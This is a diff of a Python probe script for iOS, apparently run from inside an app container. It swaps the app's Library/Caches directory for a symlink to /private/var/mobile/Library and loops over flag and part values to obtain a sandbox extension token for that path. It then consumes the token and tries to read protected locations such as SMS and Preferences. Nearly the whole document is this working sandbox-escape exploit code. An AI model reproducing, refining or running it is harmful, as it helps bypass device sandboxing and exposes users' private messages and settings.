@@ -1,24 +1,12 @@
 #!/usr/bin/env python3
-"""mg_probe.py v3.4 — stage-isolated probe with faulthandler"""
+"""mg_probe.py v3.5 — skip part>=4, self-heal symlink, test stage 10"""
 import ctypes, errno, os, sys
 
-_HAS_FH = False
-_FH_PATH = ""
 try:
     import faulthandler
-    _FH_PATH = os.path.expanduser("~/Documents/faulthandler.log")
-    try:
-        _fh_file = open(_FH_PATH, "w")
-        faulthandler.enable(file=_fh_file)
-        _HAS_FH = True
-    except Exception:
-        try:
-            faulthandler.enable()
-            _HAS_FH = True
-            _FH_PATH = "(stderr)"
-        except Exception:
-            pass
-except ImportError:
+    _fh = open(os.path.expanduser("~/Documents/faulthandler.log"), "w")
+    faulthandler.enable(file=_fh)
+except Exception:
     pass
 
 LIB = "/private/var/mobile/Library"
@@ -105,101 +93,163 @@ def mark(s):
 def s0_diag():
     mark("s0_diag")
     print("  python: %s" % ".".join(str(x) for x in sys.version_info[:3]), flush=True)
-    print("  executable: %r" % sys.executable, flush=True)
     print("  cwd: %s" % os.getcwd(), flush=True)
     print("  uid: %d" % os.getuid(), flush=True)
-    print("  faulthandler: %s" % (_FH_PATH if _HAS_FH else "OFF"), flush=True)
 
 
-def s1_stat():
-    mark("s1_stat: baseline")
+def s1_selfheal():
+    mark("s1_selfheal: check dangling symlink from previous crash")
+    base = os.getcwd()
+    if "/Data/Application/" not in base:
+        for p in ["/private/var/mobile/Containers/Data/Application"]:
+            try:
+                for name in os.listdir(p):
+                    cand = os.path.join(p, name, "Library", "Caches")
+                    if os.path.islink(cand):
+                        t = os.readlink(cand)
+                        if "Library" in t and not t.endswith("/Caches"):
+                            print("  FOUND dangling: %s -> %s" % (cand, t), flush=True)
+                            bak = cand + ".probe_bak"
+                            os.unlink(cand)
+                            if os.path.lexists(bak):
+                                os.rename(bak, cand)
+                                print("  restored from bak", flush=True)
+                            else:
+                                os.makedirs(cand, exist_ok=True)
+                                print("  recreated empty Caches", flush=True)
+            except OSError as e:
+                print("  scan error: %s" % e, flush=True)
+    else:
+        lib = os.path.join(base, "Library")
+        caches = os.path.join(lib, "Caches")
+        bak = caches + ".probe_bak"
+        if os.path.islink(caches):
+            t = os.readlink(caches)
+            print("  islink=True target=%s" % t, flush=True)
+            if "Library" in t and not t.endswith("/Caches"):
+                os.unlink(caches)
+                if os.path.lexists(bak):
+                    os.rename(bak, caches)
+                    print("  restored from bak", flush=True)
+                else:
+                    os.makedirs(caches, exist_ok=True)
+                    print("  recreated empty Caches", flush=True)
+        else:
+            print("  no dangling symlink", flush=True)
+
+
+def s2_stat():
+    mark("s2_stat: baseline")
     for p, lbl in [(LIB, "LIB"), (CF, "CF"), (CF2, "CF2")]:
         try:
             st = os.stat(p)
-            print("  OK  %-6s size=%d dir=%s" % (lbl, st.st_size, os.path.isdir(p)), flush=True)
+            print("  OK %s size=%d dir=%s" % (lbl, st.st_size, os.path.isdir(p)), flush=True)
         except OSError as e:
-            print("  ERR %-6s errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+            print("  ERR %s errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
 
 
-def s2_classes():
-    mark("s2_classes: class 0-11 no group (v2 proven)")
-    for k in range(0, 12):
-        mark("  query class=%d" % k)
-        p, t, e = q(k)
-        print("  class=%2d tok=%d %s %s" % (k, len(t) if t else 0, p, e or ""), flush=True)
-
-
-def s3_part0_f1():
-    mark("s3_part0_f1: class=7 part=0 flags=0x900000001 (v1 proven)")
-    p, t, e = q(7, groups=["group.libterm"], part=0, flags=0x900000001)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s4_part3_f2():
-    mark("s4_part3_f2: class=7 part=3 flags=0x8100000000 (v1 proven)")
-    p, t, e = q(7, groups=["group.libterm"], part=3, flags=0x8100000000)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s5_part0_f2():
-    mark("s5_part0_f2: class=7 part=0 flags=0x8100000000 (NEW)")
-    p, t, e = q(7, groups=["group.libterm"], part=0, flags=0x8100000000)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s6_part3_f1():
-    mark("s6_part3_f1: class=7 part=3 flags=0x900000001 (NEW)")
-    p, t, e = q(7, groups=["group.libterm"], part=3, flags=0x900000001)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s7_part1():
-    mark("s7_part1: class=7 part=1 flags=0x900000001 (NEW)")
-    p, t, e = q(7, groups=["group.libterm"], part=1, flags=0x900000001)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s8_part2():
-    mark("s8_part2: class=7 part=2 flags=0x900000001 (NEW)")
-    p, t, e = q(7, groups=["group.libterm"], part=2, flags=0x900000001)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s9_part4():
-    mark("s9_part4: class=7 part=4 flags=0x900000001 (NEW)")
-    p, t, e = q(7, groups=["group.libterm"], part=4, flags=0x900000001)
-    print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
-
-
-def s10_part0_f3():
-    mark("s10_part0_f3: class=7 part=0 flags=0x900000000 (NEW)")
+def s3_stage10():
+    mark("s3_stage10: class=7 part=0 flags=0x900000000 (previously untested)")
     p, t, e = q(7, groups=["group.libterm"], part=0, flags=0x900000000)
     print("  path=%s tok=%d err=%s" % (p, len(t) if t else 0, e or ""), flush=True)
 
 
+def s4_symlink_safe():
+    mark("s4_symlink_safe: symlink + parts 0-3 only (NO part=4)")
+    cwd = os.getcwd()
+    if "/Data/Application/" not in cwd:
+        print("  cwd not in APP_DATA: %s" % cwd, flush=True)
+        return
+    caches = os.path.join(cwd, "Library", "Caches")
+    bak = caches + ".probe_bak"
+    os.makedirs(os.path.dirname(caches), exist_ok=True)
+    if os.path.lexists(bak):
+        os.unlink(bak)
+    if os.path.islink(caches):
+        os.unlink(caches)
+    if not os.path.exists(caches):
+        os.makedirs(caches)
+
+    tok = None
+    try:
+        os.rename(caches, bak)
+        os.symlink(LIB, caches)
+        print("  symlink: %s -> %s" % (caches, LIB), flush=True)
+        for part in [0, 1, 2, 3]:
+            for flags in [0x8100000000, 0x900000001, 0x900000000]:
+                p, t, e = q(7, groups=["group.libterm"], part=part, flags=flags)
+                tl = len(t) if t else 0
+                tp = [x for x in (t or "").split(";") if x.startswith("/")]
+                match = any(LIB in x for x in tp)
+                print("  part=%d flags=%s tok=%d paths=%s%s" % (
+                    part, hex(flags), tl, tp[:1], " <-- MATCH" if match else ""), flush=True)
+                if match:
+                    tok = t
+                    break
+            if tok:
+                break
+    finally:
+        if os.path.islink(caches):
+            os.unlink(caches)
+        if os.path.lexists(bak):
+            os.rename(bak, caches)
+        print("  restored", flush=True)
+    return tok
+
+
+def s5_consume(tok):
+    mark("s5_consume: consume + mobile/Library read/write")
+    if not tok:
+        print("  no token to consume", flush=True)
+        return
+    h = libc.sandbox_extension_consume(tok.encode())
+    print("  consume -> handle=%d" % h, flush=True)
+    if h < 0:
+        return
+    for p, lbl in [(LIB, "LIB"), (LIB + "/Caches", "LIB/Caches"),
+                   (LIB + "/Preferences", "LIB/Preferences"),
+                   (LIB + "/SMS", "LIB/SMS"), (CF, "CF"), (CF2, "CF2")]:
+        try:
+            with open(p, "rb") as f:
+                f.read(1)
+            print("  READ OK  %s" % lbl, flush=True)
+        except OSError as e:
+            print("  READ ERR %s errno=%d (%s)" % (lbl, e.errno, errno.errorcode.get(e.errno, "?")), flush=True)
+    libc.sandbox_extension_release(h)
+    print("  released %d" % h, flush=True)
+
+
 STAGES = {
-    "0": s0_diag, "1": s1_stat, "2": s2_classes,
-    "3": s3_part0_f1, "4": s4_part3_f2, "5": s5_part0_f2,
-    "6": s6_part3_f1, "7": s7_part1, "8": s8_part2,
-    "9": s9_part4, "10": s10_part0_f3,
+    "0": s0_diag,
+    "1": s1_selfheal,
+    "2": s2_stat,
+    "3": s3_stage10,
+    "4": s4_symlink_safe,
+    "5": s5_consume,
 }
 
 if __name__ == "__main__":
+    print("=" * 60, flush=True)
+    print("v3.5 — safe ranges only (NO part>=4)", flush=True)
+    print("=" * 60, flush=True)
+
     if "--stage" in sys.argv:
         idx = sys.argv.index("--stage")
         which = sys.argv[idx + 1] if idx + 1 < len(sys.argv) else "all"
         if which == "all":
-            for n in ["0", "1", "2", "3", "4"]:
+            for n in ["0", "1", "2", "3"]:
                 STAGES[n]()
         elif which in STAGES:
-            STAGES[which]()
+            if which == "5":
+                print("stage 5 requires token — use 'all' instead", flush=True)
+            else:
+                STAGES[which]()
         else:
             print("unknown stage: %s (valid: %s)" % (which, ",".join(sorted(STAGES))), flush=True)
             sys.exit(2)
     else:
-        print("=" * 60, flush=True)
-        print("v3.4 — stage-isolated probe", flush=True)
-        print("=" * 60, flush=True)
-        for n in ["0", "1", "2", "3", "4"]:
+        for n in ["0", "1", "2", "3"]:
             STAGES[n]()
+        tok = s4_symlink_safe()
+        s5_consume(tok)
     print("\n=== DONE ===", flush=True)
